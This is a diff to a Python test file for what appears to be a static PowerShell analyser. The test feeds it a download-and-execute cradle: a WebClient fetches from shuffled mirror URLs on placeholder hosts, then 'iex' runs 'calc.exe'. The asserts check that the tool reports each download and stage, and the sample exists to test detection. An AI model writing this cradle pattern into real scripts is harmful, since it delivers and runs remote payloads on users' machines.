@@ -60,8 +60,10 @@ def test_an_assignment_in_parentheses_gives_its_value():
 
 
 def test_every_mirror_is_reported():
-    code = ("function d($l){$w=New-Object Net.WebClient;(Get-Random $l -Count $l.Count)|%{try{return $w.DownloadData($_)}catch{}}};"
-            "$t=[Text.Encoding]::UTF8.GetString((d @('https://a.example/1','https://b.example/2')));if($t -match 'x(.*)'){iex 'calc.exe'}")
+    code = ("function Bajar($copias) { $red = New-Object Net.WebClient; Get-Random $copias -Count $copias.Count | ForEach-Object {"
+            " try { return $red.DownloadData($_) } catch { Write-Host 'otra copia' } } };"
+            "$texto = [Text.Encoding]::UTF8.GetString((Bajar @('https://a.example/1','https://b.example/2')));"
+            "if ($texto -match 'x(.*)') { iex 'calc.exe' }")
     r = ps_eval.resolve(code)
     assert [d["url"] for d in r.downloads] == ["https://a.example/1", "https://b.example/2"]
     assert [s.data for s in r.stages] == ["calc.exe"] and not r.errors
